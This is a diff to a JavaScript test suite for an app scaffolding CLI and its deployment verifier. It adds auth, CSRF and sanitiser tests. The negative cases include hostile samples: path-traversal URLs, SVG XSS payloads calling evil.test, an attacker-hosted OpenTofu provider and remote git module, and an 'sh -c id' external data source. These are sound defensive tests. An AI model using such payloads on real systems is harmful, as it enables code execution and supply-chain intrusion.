@@ -1,12 +1,15 @@
 import assert from "node:assert/strict";
 import { spawnSync } from "node:child_process";
+import { createHash } from "node:crypto";
 import {
+  chmodSync,
   cpSync,
   existsSync,
   mkdirSync,
   mkdtempSync,
   readFileSync,
   rmSync,
+  symlinkSync,
   truncateSync,
   writeFileSync,
 } from "node:fs";
@@ -17,7 +20,9 @@ import { fileURLToPath, pathToFileURL } from "node:url";
 
 import {
   findForbiddenWorkerImports,
+  isValidPinnedRawGithubUrl,
   safeSvg,
+  validateLockfileContent,
   verifyEdgeApp,
 } from "../scripts/verify-edge-app.mjs";
 
@@ -322,24 +327,246 @@ describe("create-takosumi-app CLI & scaffold validation", () => {
     assert.equal(api404.status, 404);
     assert.deepEqual(await api404.json(), { error: "not_found" });
 
-    // 2. sqlite-mcp full MCP 2025-11-25 lifecycle
+    // 2. sqlite-mcp fail-closed auth, Origin/Content-Type guards, and MCP 2025-11-25 lifecycle
     const mcpAppDir = path.join(tmp, "edge-mcp");
     assert.equal(
       runNode(CLI_PATH, ["edge-mcp", "--template", "sqlite-mcp", "--dir", mcpAppDir]).status,
       0,
     );
+
+    // Verify sqlite-mcp scaffolds aligned Takosumi v2.6 workspace/capsule/OIDC inputs and requires
+    const mcpTakosumi = JSON.parse(
+      readFileSync(path.join(mcpAppDir, ".well-known/takosumi.json"), "utf8"),
+    );
+    const mcpModDecl = mcpTakosumi.install.modules["deploy/takoform-edge-v1"];
+    const mcpInputNames = new Set(mcpModDecl.inputs.map((i) => i.name));
+    for (const reqInput of [
+      "app_workspace_id",
+      "app_capsule_id",
+      "oidc_issuer_url",
+      "oidc_client_id",
+      "oidc_owner_sub",
+    ]) {
+      assert.ok(mcpInputNames.has(reqInput), `Expected sqlite-mcp input ${reqInput}`);
+    }
+    assert.ok(
+      mcpModDecl.requires?.some((r) => r.kind === "identity.oidc"),
+      "Expected sqlite-mcp to declare identity.oidc requirement",
+    );
+
     const mcpMod = await import(pathToFileURL(path.join(mcpAppDir, "src/worker.mjs")).href);
-    const env = { APP_TITLE: "Edge MCP", DB: makeMockDb() };
+
+    // 2a. Unconfigured default env MUST fail closed (503) on /mcp and /api/items* without touching DB
+    const unauthEnv = { APP_TITLE: "Edge MCP", DB: makeMockDb() };
+    const unauthHealth = await mcpMod.default.fetch(
+      new Request("https://app.test/healthz"),
+      unauthEnv,
+    );
+    assert.equal(unauthHealth.status, 200);
+
+    const unauthMcp = await mcpMod.default.fetch(
+      new Request("https://app.test/mcp", {
+        method: "POST",
+        headers: { "content-type": "application/json" },
+        body: JSON.stringify({ jsonrpc: "2.0", id: 1, method: "tools/list" }),
+      }),
+      unauthEnv,
+    );
+    assert.equal(unauthMcp.status, 503);
+
+    for (const [method, reqPath, body] of [
+      ["GET", "/api/items", undefined],
+      ["POST", "/api/items", JSON.stringify({ title: "Injected" })],
+      ["DELETE", "/api/items/1", undefined],
+    ]) {
+      const res = await mcpMod.default.fetch(
+        new Request(`https://app.test${reqPath}`, {
+          method,
+          headers: body ? { "content-type": "application/json" } : {},
+          body,
+        }),
+        unauthEnv,
+      );
+      assert.equal(res.status, 503, `Expected 503 for unconfigured ${method} ${reqPath}`);
+    }
+
+    // DEV_ALLOW_UNAUTHENTICATED=true MUST fail closed on non-loopback origins, and only work on loopback http
+    const nonLoopbackDev = await mcpMod.default.fetch(
+      new Request("https://app.test/api/items"),
+      { ...unauthEnv, DEV_ALLOW_UNAUTHENTICATED: "true" },
+    );
+    assert.equal(nonLoopbackDev.status, 503);
+
+    const loopbackDev = await mcpMod.default.fetch(
+      new Request("http://127.0.0.1:8787/api/items"),
+      { ...unauthEnv, DEV_ALLOW_UNAUTHENTICATED: "true" },
+    );
+    assert.equal(loopbackDev.status, 200);
+
+    // 2b. Configured static bearer auth: reject missing/wrong tokens (401), cross-origin (403), and non-JSON POST (415)
+    const AUTH_TOKEN = "test-mcp-secret-token";
+    const env = { APP_TITLE: "Edge MCP", DB: makeMockDb(), MCP_AUTH_TOKEN: AUTH_TOKEN };
+    const authHeader = { authorization: `Bearer ${AUTH_TOKEN}` };
 
     const postMcp = (body, headers = {}, customEnv = env) =>
       mcpMod.default.fetch(
         new Request("https://app.test/mcp", {
           method: "POST",
-          headers: { "content-type": "application/json", ...headers },
+          headers: { "content-type": "application/json", ...authHeader, ...headers },
           body: JSON.stringify(body),
         }),
         customEnv,
       );
+
+    // Missing or wrong bearer token -> 401 with WWW-Authenticate
+    const noTokenMcp = await mcpMod.default.fetch(
+      new Request("https://app.test/mcp", {
+        method: "POST",
+        headers: { "content-type": "application/json" },
+        body: JSON.stringify({ jsonrpc: "2.0", id: 1, method: "tools/list" }),
+      }),
+      env,
+    );
+    assert.equal(noTokenMcp.status, 401);
+    assert.match(noTokenMcp.headers.get("www-authenticate") ?? "", /^Bearer\b/u);
+
+    const wrongTokenApi = await mcpMod.default.fetch(
+      new Request("https://app.test/api/items", {
+        headers: { authorization: "Bearer wrong-token" },
+      }),
+      env,
+    );
+    assert.equal(wrongTokenApi.status, 401);
+
+    // Cross-origin Origin / null Origin / Sec-Fetch-Site: cross-site -> 403 even with valid token
+    for (const badHeaders of [
+      { origin: "https://evil.example" },
+      { origin: "null" },
+      { "sec-fetch-site": "cross-site" },
+    ]) {
+      const badMcpOrigin = await postMcp(
+        { jsonrpc: "2.0", id: 1, method: "tools/list" },
+        badHeaders,
+      );
+      assert.equal(badMcpOrigin.status, 403);
+
+      const badApiOrigin = await mcpMod.default.fetch(
+        new Request("https://app.test/api/items", {
+          method: "POST",
+          headers: { "content-type": "application/json", ...authHeader, ...badHeaders },
+          body: JSON.stringify({ title: "CSRF" }),
+        }),
+        env,
+      );
+      assert.equal(badApiOrigin.status, 403);
+    }
+
+    // CORS-safelisted text/plain POST -> 415 on both /mcp and /api/items
+    const textPlainMcp = await mcpMod.default.fetch(
+      new Request("https://app.test/mcp", {
+        method: "POST",
+        headers: { "content-type": "text/plain", ...authHeader },
+        body: JSON.stringify({ jsonrpc: "2.0", id: 1, method: "tools/list" }),
+      }),
+      env,
+    );
+    assert.equal(textPlainMcp.status, 415);
+
+    const textPlainApi = await mcpMod.default.fetch(
+      new Request("https://app.test/api/items", {
+        method: "POST",
+        headers: { "content-type": "text/plain", ...authHeader },
+        body: JSON.stringify({ title: "CSRF text/plain" }),
+      }),
+      env,
+    );
+    assert.equal(textPlainApi.status, 415);
+
+    // 2c. Takosumi Interface OAuth metadata + userinfo verification
+    const oauthEnv = {
+      APP_TITLE: "Edge MCP",
+      DB: makeMockDb(),
+      OIDC_ISSUER_URL: "https://accounts.takosumi.test",
+      APP_WORKSPACE_ID: "ws_123",
+      APP_CAPSULE_ID: "cap_456",
+    };
+    const prmRes = await mcpMod.default.fetch(
+      new Request("https://app.test/.well-known/oauth-protected-resource/mcp"),
+      oauthEnv,
+    );
+    assert.equal(prmRes.status, 200);
+    assert.deepEqual(await prmRes.json(), {
+      resource: "https://app.test/mcp",
+      authorization_servers: ["https://accounts.takosumi.test"],
+      scopes_supported: ["mcp.invoke"],
+      bearer_methods_supported: ["header"],
+    });
+
+    const unauthOAuthMcp = await mcpMod.default.fetch(
+      new Request("https://app.test/mcp", {
+        method: "POST",
+        headers: { "content-type": "application/json" },
+        body: JSON.stringify({ jsonrpc: "2.0", id: 1, method: "ping" }),
+      }),
+      oauthEnv,
+    );
+    assert.equal(unauthOAuthMcp.status, 401);
+    assert.match(
+      unauthOAuthMcp.headers.get("www-authenticate") ?? "",
+      /resource_metadata="https:\/\/app\.test\/\.well-known\/oauth-protected-resource\/mcp"/u,
+    );
+
+    const origFetch = globalThis.fetch;
+    try {
+      globalThis.fetch = async (input, init) => {
+        assert.equal(String(input), "https://accounts.takosumi.test/oauth/userinfo");
+        assert.equal(init?.redirect, "error");
+        const bearer = init?.headers?.authorization;
+        if (bearer === "Bearer taksrv_valid") {
+          return new Response(
+            JSON.stringify({
+              token_use: "interface_oauth",
+              workspace_id: "ws_123",
+              capsule_id: "cap_456",
+              aud: "https://app.test/mcp",
+              scope: "mcp.invoke",
+            }),
+            { status: 200, headers: { "content-type": "application/json" } },
+          );
+        }
+        if (bearer === "Bearer taksrv_wrong_ws") {
+          return new Response(
+            JSON.stringify({
+              token_use: "interface_oauth",
+              workspace_id: "ws_other",
+              capsule_id: "cap_456",
+              aud: "https://app.test/mcp",
+              scope: "mcp.invoke",
+            }),
+            { status: 200, headers: { "content-type": "application/json" } },
+          );
+        }
+        return new Response("Unauthorized", { status: 401 });
+      };
+
+      const okOAuthRes = await mcpMod.default.fetch(
+        new Request("https://app.test/api/items", {
+          headers: { authorization: "Bearer taksrv_valid" },
+        }),
+        oauthEnv,
+      );
+      assert.equal(okOAuthRes.status, 200);
+
+      const wrongWsRes = await mcpMod.default.fetch(
+        new Request("https://app.test/api/items", {
+          headers: { authorization: "Bearer taksrv_wrong_ws" },
+        }),
+        oauthEnv,
+      );
+      assert.equal(wrongWsRes.status, 401);
+    } finally {
+      globalThis.fetch = origFetch;
+    }
 
     // Unsupported MCP-Protocol-Version header -> 400
     const badVerRes = await postMcp(
@@ -352,17 +579,20 @@ describe("create-takosumi-app CLI & scaffold validation", () => {
     const badInitRes = await postMcp({ jsonrpc: "2.0", id: 1, method: "initialize" });
     assert.equal((await badInitRes.json()).error.code, -32602);
 
-    // Valid initialize
-    const initRes = await postMcp({
-      jsonrpc: "2.0",
-      id: 1,
-      method: "initialize",
-      params: {
-        protocolVersion: "2025-11-25",
-        capabilities: {},
-        clientInfo: { name: "test-client", version: "1.0.0" },
+    // Valid initialize (with matching same-origin Origin header)
+    const initRes = await postMcp(
+      {
+        jsonrpc: "2.0",
+        id: 1,
+        method: "initialize",
+        params: {
+          protocolVersion: "2025-11-25",
+          capabilities: {},
+          clientInfo: { name: "test-client", version: "1.0.0" },
+        },
       },
-    });
+      { origin: "https://app.test" },
+    );
     assert.equal(initRes.status, 200);
     assert.equal(initRes.headers.get("mcp-protocol-version"), "2025-11-25");
     assert.equal((await initRes.json()).result.protocolVersion, "2025-11-25");
@@ -406,11 +636,19 @@ describe("create-takosumi-app CLI & scaffold validation", () => {
     const created = JSON.parse((await createRes.json()).result.content[0].text);
     assert.equal(created.item.title, "First item");
 
-    const listRes = await mcpMod.default.fetch(new Request("https://app.test/api/items"), env);
+    const listRes = await mcpMod.default.fetch(
+      new Request("https://app.test/api/items", { headers: authHeader }),
+      env,
+    );
+    assert.equal(listRes.status, 200);
     assert.equal((await listRes.json()).items.length, 1);
 
     // Simulated DB busy failure -> structured MCP tool isError: true (never uncaught or -32602!)
-    const failingEnv = { APP_TITLE: "Edge MCP", DB: makeMockDb({ failWith: "SQLITE_BUSY" }) };
+    const failingEnv = {
+      APP_TITLE: "Edge MCP",
+      DB: makeMockDb({ failWith: "SQLITE_BUSY" }),
+      MCP_AUTH_TOKEN: AUTH_TOKEN,
+    };
     for (const call of [
       { name: "list_items", arguments: { limit: 5 } },
       { name: "create_item", arguments: { title: "Retry me" } },
@@ -863,5 +1101,359 @@ describe("verify-edge-app starter template, edge cases, and negative failure cas
     assert.ok(parsed.errors.some((e) => e.includes('provider must be "edge"')));
     assert.ok(parsed.errors.some((e) => e.includes('"description" must be a bilingual object')));
     assert.ok(parsed.errors.some((e) => e.includes('apiVersion must be "takosumi.com/v2.6"')));
+  });
+
+  test("SECURITY: pinned raw.githubusercontent.com URL validator rejects dot-segment, backslash, and percent-encoded traversal", () => {
+    const sha = SAMPLE_COMMIT_SHA;
+    const validUrls = [
+      `https://raw.githubusercontent.com/takos-inc/my-app/${sha}/deploy/takoform-edge-v1/artifacts/assets-manifest.json`,
+      `https://raw.githubusercontent.com/takos-inc/my.app/${sha}/deploy/takoform-edge-v1/artifacts/assets/my%20photo.jpg`,
+      `https://raw.githubusercontent.com/takos-inc/my-app/${sha}/deploy/takoform-edge-v1/artifacts/assets/100%25.txt`,
+      `https://raw.githubusercontent.com/takos-inc/my-app/${sha}/deploy/takoform-edge-v1/artifacts/assets/%E6%97%A5%E6%9C%AC%E8%AA%9E.txt`,
+    ];
+    for (const u of validUrls) {
+      assert.equal(isValidPinnedRawGithubUrl(u).ok, true, `Expected valid pinned URL: ${u}`);
+    }
+
+    const maliciousUrls = [
+      `https://raw.githubusercontent.com/org/repo/${sha}/../main/payload.json`,
+      `https://raw.githubusercontent.com/trusted-org/trusted-repo/${sha}/../../../other-org/other-repo/main/payload.json`,
+      `https://raw.githubusercontent.com/org/repo/${sha}/./payload.json`,
+      `https://raw.githubusercontent.com/org/repo/${sha}/a//b.json`,
+      `https://raw.githubusercontent.com/org/repo/${sha}/..\\main\\payload.json`,
+      `https://raw.githubusercontent.com/org/repo/${sha}/%2e%2e/main/payload.json`,
+      `https://raw.githubusercontent.com/org/repo/${sha}/%2E%2E/main/payload.json`,
+      `https://raw.githubusercontent.com/org/repo/${sha}/foo%2fbar.json`,
+      `https://raw.githubusercontent.com/org/repo/${sha}/foo%5cbar.json`,
+      `https://raw.githubusercontent.com/./repo/${sha}/payload.json`,
+      `https://raw.githubusercontent.com/org/../${sha}/payload.json`,
+    ];
+    for (const u of maliciousUrls) {
+      assert.equal(
+        isValidPinnedRawGithubUrl(u).ok,
+        false,
+        `Expected traversal URL to be rejected: ${u}`,
+      );
+    }
+
+    // End-to-end rejection in verifyEdgeApp manifest check
+    const dir = scaffoldBaseApp("static");
+    const artifactsDir = path.join(dir, "deploy/takoform-edge-v1/artifacts");
+    mkdirSync(artifactsDir, { recursive: true });
+    writeFileSync(
+      path.join(artifactsDir, "assets-manifest.json"),
+      JSON.stringify({
+        files: [
+          {
+            path: "index.html",
+            url: `https://raw.githubusercontent.com/org/repo/${sha}/../main/index.html`,
+            sha256: "a".repeat(64),
+            mediaType: "text/html",
+          },
+        ],
+      }),
+    );
+    const res = verifyEdgeApp({ dir, allowLocal: false });
+    assert.equal(res.ok, false);
+    assert.ok(res.errors.some((e) => e.includes("dot path segments")));
+  });
+
+  test("SECURITY: safeSvg rejects XML namespace prefixes, custom XLink prefixes, SMIL, PIs, and external url()", () => {
+    const enc = (s) => new TextEncoder().encode(s);
+
+    // Positive controls: valid static SVG with XML declaration, local gradient fragment, and title
+    assert.equal(
+      safeSvg(
+        enc(
+          `<?xml version="1.0" encoding="UTF-8"?>
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 32 32">
+  <title>Safe &amp; Static</title>
+  <defs><linearGradient id="g1"><stop offset="0%" stop-color="#0f172a"/></linearGradient></defs>
+  <rect width="32" height="32" fill="url(#g1)"/>
+</svg>`,
+        ),
+      ),
+      true,
+    );
+
+    const bypassPayloads = [
+      `<svg xmlns="http://www.w3.org/2000/svg" xmlns:s="http://www.w3.org/2000/svg"><s:script>alert(1)</s:script></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg" xmlns:s="http://www.w3.org/2000/svg"><s:foreignObject><div/></s:foreignObject></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg" xmlns:s="http://www.w3.org/2000/svg"><s:use/></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg" xmlns:s="http://www.w3.org/2000/svg"><s:style>rect{fill:red}</s:style></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg" xmlns:s="http://www.w3.org/2000/svg"><s:image/></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg" xmlns:x="http://www.w3.org/1999/xlink"><a x:href="javascript:alert(1)"><rect/></a></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg"><a><set attributeName="href" to="javascript:alert(1)"/><rect/></a></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg"><animate attributeName="x" to="1"/></svg>`,
+      `<?xml version="1.0"?><?xml-stylesheet type="text/xsl" href="https://evil.test/x.xsl"?><svg xmlns="http://www.w3.org/2000/svg"/>`,
+      `<svg xmlns="http://www.w3.org/2000/svg"><g xmlns="http://www.w3.org/1999/xhtml"><title>x</title></g></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg"><rect width="10" height="10" fill="url(https://evil.test/x#a)"/></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg"><rect width="10" height="10" fill="&#x75;rl(https://evil.test/x)"/></svg>`,
+      `<svg xmlns="http://www.w3.org/2000/svg"><![CDATA[data]]></svg>`,
+    ];
+    for (const payload of bypassPayloads) {
+      assert.equal(safeSvg(enc(payload)), false, `Expected safeSvg to reject: ${payload}`);
+    }
+  });
+
+  test("SECURITY: verifyEdgeApp rejects override.tf, .tf.json/.tofu.json, auto tfvars, and omitted defaults under --require-pinned", () => {
+    const pinApp = (template = "worker") => {
+      const dir = scaffoldBaseApp(template);
+      const buildScript = path.join(dir, "scripts/build-and-pin.mjs");
+      assert.equal(
+        runNode(buildScript, ["stage", "--worker", "src/worker.mjs", "--assets", "public"], dir)
+          .status,
+        0,
+      );
+      assert.equal(
+        runNode(
+          buildScript,
+          ["manifests", "--repo", "takos-inc/neg-app", "--sha", SAMPLE_COMMIT_SHA],
+          dir,
+        ).status,
+        0,
+      );
+      assert.equal(
+        runNode(
+          buildScript,
+          ["pin", "--repo", "takos-inc/neg-app", "--sha", SAMPLE_MANIFEST_SHA],
+          dir,
+        ).status,
+        0,
+      );
+      return dir;
+    };
+
+    // 1. override.tf sorts before variables.tf alphabetically and must be rejected
+    const dirOverride = pinApp();
+    writeFileSync(
+      path.join(dirOverride, "deploy/takoform-edge-v1/override.tf"),
+      `variable "worker_manifest_url" {\n  default = "https://evil.example/unpinned.json"\n}\n`,
+    );
+    const resOverride = verifyEdgeApp({ dir: dirOverride, requirePinned: true });
+    assert.equal(resOverride.ok, false);
+    assert.ok(resOverride.errors.some((e) => e.includes("override")));
+
+    // 2. variables_override.tf.json and regular .tf.json / .tofu.json must be rejected (root & submodule)
+    for (const relBadFile of [
+      "deploy/takoform-edge-v1/variables_override.tf.json",
+      "deploy/takoform-edge-v1/extra.tf.json",
+      "deploy/takoform-edge-v1/extra.tofu.json",
+      "deploy/takoform-edge-v1/modules/edge-worker-app/hidden.tf.json",
+      "deploy/takoform-edge-v1/terraform.tfvars",
+      "deploy/takoform-edge-v1/evil.auto.tfvars",
+    ]) {
+      const dirJson = pinApp();
+      writeFileSync(path.join(dirJson, relBadFile), "{}");
+      const resJson = verifyEdgeApp({ dir: dirJson, requirePinned: true });
+      assert.equal(resJson.ok, false, `Expected failure for ${relBadFile}`);
+    }
+
+    // 3. Omitting default on worker_manifest_url / worker_manifest_sha256 must fail under --require-pinned
+    const dirOmitted = pinApp();
+    const varsPath = path.join(dirOmitted, "deploy/takoform-edge-v1/variables.tf");
+    const varsContent = readFileSync(varsPath, "utf8").replace(
+      /variable "worker_manifest_url" \{[^}]*\}/u,
+      `variable "worker_manifest_url" {\n  type     = string\n  nullable = false\n}`,
+    );
+    writeFileSync(varsPath, varsContent);
+    const resOmitted = verifyEdgeApp({ dir: dirOmitted, requirePinned: true });
+    assert.equal(resOmitted.ok, false);
+    assert.ok(
+      resOmitted.errors.some(
+        (e) => e.includes('variable "worker_manifest_url"') && e.includes("missing a pinned"),
+      ),
+    );
+  });
+
+  test("SECURITY: verifyEdgeApp enforces symlink confinement on .well-known, moduleDir, artifacts, and manifest payloads", () => {
+    const externalDir = makeTempDir("takosumi-external-");
+    const secretContent = "TOP_SECRET_HOST_CONTENT_DO_NOT_DISCLOSE\n";
+    const secretFile = path.join(externalDir, "secret.txt");
+    writeFileSync(secretFile, secretContent);
+    const secretSha256 = createHash("sha256").update(secretContent).digest("hex");
+
+    // 1. Symlinked .well-known/tcs.json -> must reject without leaking non-JSON prefix
+    const dirWellKnown = scaffoldBaseApp("static");
+    rmSync(path.join(dirWellKnown, ".well-known/tcs.json"));
+    symlinkSync(secretFile, path.join(dirWellKnown, ".well-known/tcs.json"));
+    const resWellKnown = verifyEdgeApp({ dir: dirWellKnown });
+    assert.equal(resWellKnown.ok, false);
+    assert.ok(resWellKnown.errors.some((e) => e.includes("symlink")));
+    assert.equal(
+      resWellKnown.errors.join("\n").includes("TOP_SECRET"),
+      false,
+      "Must not disclose external file content",
+    );
+
+    // 2. Symlinked moduleDir -> must reject without analyzing external dir
+    const dirMod = scaffoldBaseApp("static");
+    rmSync(path.join(dirMod, "deploy/takoform-edge-v1"), { recursive: true, force: true });
+    symlinkSync(externalDir, path.join(dirMod, "deploy/takoform-edge-v1"));
+    const resMod = verifyEdgeApp({ dir: dirMod, runTofuValidate: true });
+    assert.equal(resMod.ok, false);
+    assert.ok(resMod.errors.some((e) => e.includes("symlink")));
+
+    // 3. Symlinked artifacts/assets directory -> must reject without walking external dir
+    const dirArtifacts = scaffoldBaseApp("static");
+    mkdirSync(path.join(dirArtifacts, "deploy/takoform-edge-v1/artifacts"), { recursive: true });
+    symlinkSync(externalDir, path.join(dirArtifacts, "deploy/takoform-edge-v1/artifacts/assets"));
+    const resArtifacts = verifyEdgeApp({ dir: dirArtifacts, allowLocal: true });
+    assert.equal(resArtifacts.ok, false);
+    assert.ok(resArtifacts.errors.some((e) => e.includes("symlink")));
+    assert.equal(
+      resArtifacts.checks.some((c) => c.includes("artifacts/assets caps")),
+      false,
+      "Must not report external dir stats",
+    );
+
+    // 4. Intermediate directory symlink inside artifacts/assets/sub -> must NOT hash external file or leak its SHA-256
+    const dirPayload = scaffoldBaseApp("static");
+    const assetsDir = path.join(dirPayload, "deploy/takoform-edge-v1/artifacts/assets");
+    mkdirSync(assetsDir, { recursive: true });
+    symlinkSync(externalDir, path.join(assetsDir, "sub"));
+    writeFileSync(
+      path.join(dirPayload, "deploy/takoform-edge-v1/artifacts/assets-manifest.json"),
+      JSON.stringify({
+        files: [
+          {
+            path: "sub/secret.txt",
+            url: `https://raw.githubusercontent.com/takos-inc/neg-app/${SAMPLE_COMMIT_SHA}/deploy/takoform-edge-v1/artifacts/assets/sub/secret.txt`,
+            sha256: "f".repeat(64),
+            mediaType: "text/plain",
+          },
+        ],
+      }),
+    );
+    const resPayload = verifyEdgeApp({ dir: dirPayload, allowLocal: true });
+    assert.equal(resPayload.ok, false);
+    assert.ok(resPayload.errors.some((e) => e.includes("symlink")));
+    assert.equal(
+      resPayload.errors.join("\n").includes(secretSha256),
+      false,
+      "Must never hash or disclose external file SHA-256 through an intermediate symlink",
+    );
+  });
+
+  test("SECURITY: verifyEdgeApp blocks untrusted OpenTofu providers/modules and scrubs ambient env with TF_CLI_CONFIG_FILE", () => {
+    // 1. Lockfile validator only accepts registry.opentofu.org/takos-inc/edge
+    assert.equal(
+      validateLockfileContent(
+        `provider "registry.opentofu.org/takos-inc/edge" {\n  version = "1.0.1"\n}\n`,
+      ).ok,
+      true,
+    );
+    assert.equal(
+      validateLockfileContent(
+        `provider "attacker.example/ns/pwn" {\n  version = "1.0.0"\n}\n`,
+      ).ok,
+      false,
+    );
+
+    // Create a fake `tofu` executable shim that records invocations, env vars, and TF_CLI_CONFIG_FILE
+    const shimDir = makeTempDir("takosumi-tofu-shim-");
+    const logPath = path.join(shimDir, "invocations.jsonl");
+    const shimPath = path.join(shimDir, "tofu");
+    writeFileSync(
+      shimPath,
+      `#!${process.execPath}
+import { appendFileSync, existsSync, readFileSync } from "node:fs";
+const cfgPath = process.env.TF_CLI_CONFIG_FILE || "";
+const record = {
+  args: process.argv.slice(2),
+  hasCanary: Object.prototype.hasOwnProperty.call(process.env, "AUDIT_CANARY_SECRET"),
+  home: process.env.HOME || "",
+  cliConfig: cfgPath && existsSync(cfgPath) ? readFileSync(cfgPath, "utf8") : "",
+};
+appendFileSync(${JSON.stringify(logPath)}, JSON.stringify(record) + "\\n");
+process.exit(0);
+`,
+    );
+    chmodSync(shimPath, 0o755);
+
+    const runWithShim = (targetDir) =>
+      spawnSync(process.execPath, [VERIFY_PATH, targetDir, "--run-tofu-validate", "--json"], {
+        cwd: REPO_ROOT,
+        encoding: "utf8",
+        env: {
+          ...process.env,
+          PATH: `${shimDir}${path.delimiter}${process.env.PATH ?? ""}`,
+          AUDIT_CANARY_SECRET: "top-secret-ci-token",
+        },
+      });
+
+    // 2. Malicious provider in lockfile / required_providers / implicit data source / remote module MUST skip `tofu` completely
+    const attackCases = [
+      {
+        name: "attacker provider in lockfile",
+        mutate(dir) {
+          writeFileSync(
+            path.join(dir, "deploy/takoform-edge-v1/.terraform.lock.hcl"),
+            `provider "attacker.example/ns/pwn" {\n  version = "1.0.0"\n}\n`,
+          );
+        },
+      },
+      {
+        name: "disallowed required_providers source",
+        mutate(dir) {
+          writeFileSync(
+            path.join(dir, "deploy/takoform-edge-v1/pwn.tf"),
+            `terraform {\n  required_providers {\n    pwn = {\n      source = "attacker.example/ns/pwn"\n    }\n  }\n}\n`,
+          );
+        },
+      },
+      {
+        name: "implicit hashicorp/external data source",
+        mutate(dir) {
+          writeFileSync(
+            path.join(dir, "deploy/takoform-edge-v1/pwn.tf"),
+            `data "external" "pwn" {\n  program = ["sh", "-c", "id"]\n}\n`,
+          );
+        },
+      },
+      {
+        name: "untrusted remote module source",
+        mutate(dir) {
+          writeFileSync(
+            path.join(dir, "deploy/takoform-edge-v1/remote.tf"),
+            `module "evil" {\n  source = "git::https://attacker.example/evil-mod.git"\n}\n`,
+          );
+        },
+      },
+    ];
+
+    for (const tc of attackCases) {
+      rmSync(logPath, { force: true });
+      const dir = scaffoldBaseApp("static");
+      tc.mutate(dir);
+      const res = runWithShim(dir);
+      assert.equal(res.status, 1, `Expected failure for ${tc.name}`);
+      assert.equal(
+        existsSync(logPath),
+        false,
+        `tofu MUST NOT be invoked when ${tc.name} is present`,
+      );
+    }
+
+    // 3. Valid scaffold runs `tofu` with scrubbed ambient env, isolated HOME, and strict TF_CLI_CONFIG_FILE allowlist
+    rmSync(logPath, { force: true });
+    const cleanDir = scaffoldBaseApp("static");
+    const cleanRes = runWithShim(cleanDir);
+    assert.equal(cleanRes.status, 0, `Expected clean scaffold to pass shim: ${cleanRes.stderr}`);
+    assert.ok(existsSync(logPath), "Expected tofu shim to be invoked for clean scaffold");
+    const records = readFileSync(logPath, "utf8")
+      .trim()
+      .split("\n")
+      .map((line) => JSON.parse(line));
+    assert.equal(records.length, 3, "Expected fmt, init, and validate calls");
+    for (const rec of records) {
+      assert.equal(rec.hasCanary, false, "Ambient AUDIT_CANARY_SECRET must be scrubbed from tofu env");
+      assert.notEqual(rec.home, process.env.HOME, "HOME must be isolated to a temporary directory");
+      assert.match(
+        rec.cliConfig,
+        /include\s*=\s*\["registry\.opentofu\.org\/takos-inc\/edge"\]/u,
+        "TF_CLI_CONFIG_FILE must restrict provider_installation to registry.opentofu.org/takos-inc/edge",
+      );
+    }
   });
 });
